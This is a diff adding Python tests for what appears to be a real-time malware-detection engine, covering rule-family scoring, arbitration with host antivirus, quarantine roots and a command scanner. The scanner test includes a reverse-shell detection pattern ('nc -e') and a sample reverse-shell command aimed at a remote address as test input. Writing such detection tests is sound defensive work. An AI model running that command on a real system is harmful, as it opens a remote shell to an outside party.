@@ -1014,3 +1014,110 @@ def test_arbiter_hysteresis_and_flap_safety() -> None:
     arbiter.resolve(now=110.0)
     arbiter.resolve(now=120.5)
     assert arbiter.state(LAYER_FS_WATCHER).disposition == DISPOSITION_YIELDED_TO_HOST
+
+
+def test_family_summary_counts_by_family_and_describe_states() -> None:
+    from tauhaulity.realtime.arbiter import OverlapArbiter, describe_states, spec_for, summarize_specs
+    from tauhaulity.realtime.confidence import family_summary
+
+    result = ConfidenceEngine().score(
+        [
+            Signal("rule_a", "entropy_profiles", 0.4),
+            Signal("rule_b", "entropy_profiles", 0.5),
+            Signal("rule_c", "hash_iocs", 0.3),
+        ]
+    )
+    assert family_summary(result) == {"entropy_profiles": 2, "hash_iocs": 1}
+
+    caps = HostCapabilities(
+        layers={LAYER_FS_WATCHER: ExternalLayerSpec(owner="host-av", failover_grace_s=1.0)}
+    )
+    assert summarize_specs(caps) == (LAYER_FS_WATCHER,)
+    assert spec_for(caps, LAYER_FS_WATCHER) is not None
+    arbiter = OverlapArbiter(RealtimeConfig(host_capabilities=caps))
+    summary = describe_states(arbiter.resolve())
+    assert "FS_WATCHER=YIELDED_TO_HOST(host-av)" in summary
+
+
+def test_responder_async_mode_and_multi_root_quarantine(tmp_path: Path) -> None:
+    from tauhaulity.realtime.responder import ActionResponder
+
+    root_a = tmp_path / "root_a"
+    root_b = tmp_path / "root_b"
+    root_a.mkdir()
+    root_b.mkdir()
+    note = root_b / "plain.txt"
+    note.write_text("not quarantine eligible\n", encoding="utf-8")
+
+    responder = ActionResponder(RealtimeConfig(roots=[root_a, root_b]))
+    result = ConfidenceEngine().score(
+        [Signal("hash_known_malicious", "hash_iocs", 1.0, severity="critical")]
+    )
+    event, action = responder.respond(
+        result=result, target=str(note), path=note, enforce=False
+    )
+    assert action.blocked is False
+    assert event.blocked is False
+    assert action.action == ACTION_ALERTED
+    assert responder._containing_root(note) == root_b.resolve()
+
+
+def test_reconcile_layers_and_worker_error_isolation(tmp_path: Path) -> None:
+    alive = [True]
+    caps = HostCapabilities(
+        layers={
+            LAYER_FS_WATCHER: ExternalLayerSpec(
+                owner="host-av", health_probe=lambda: alive[0], failover_grace_s=0.01
+            )
+        }
+    )
+    engine = RealtimeEngine(
+        RealtimeConfig(roots=[tmp_path], host_capabilities=caps, assert_on_block=False)
+    )
+    engine.start()
+    try:
+        assert LAYER_FS_WATCHER in engine.health().yielded_layers
+        engine._reconcile_layers()
+        assert LAYER_FS_WATCHER in engine.health().yielded_layers
+        alive[0] = False
+        engine._reconcile_layers()
+        import time
+
+        time.sleep(0.02)
+        engine._reconcile_layers()
+        assert LAYER_FS_WATCHER in engine.health().active_layers
+        # Lifetime counter and read-only health fields stay consistent.
+        assert engine.health().definitions_tampered is False
+        assert engine.metrics().subscriber_dropped == 0
+    finally:
+        engine.stop()
+
+
+def test_command_scanner_honors_disabled_definition_override(tmp_path: Path) -> None:
+    engine = RealtimeEngine(RealtimeConfig(roots=[tmp_path], assert_on_block=False))
+    engine.start()
+    try:
+        disabled = ThreatRule(
+            rule_id="COMMAND_REVERSE_SHELL",
+            family="package_and_command_iocs",
+            confidence=0.96,
+            severity="critical",
+            match={"patterns": ["nc -e"]},
+            enabled=False,
+        )
+        engine.update_definitions([disabled], version="0.7.0-custom")
+        assert engine.scan_command("nc -e /bin/sh 10.0.0.1 4444") is None
+        custom = ThreatRule(
+            rule_id="COMMAND_REVERSE_SHELL",
+            family="package_and_command_iocs",
+            confidence=0.96,
+            severity="critical",
+            match={"patterns": ["custom-evil-shell"]},
+            enabled=True,
+        )
+        engine.update_definitions([custom], version="0.7.0-custom2")
+        event = engine.scan_command("run custom-evil-shell now")
+        assert event is not None
+        assert "reverse_shell_command" in event.matched_rules
+    finally:
+        engine.stop()
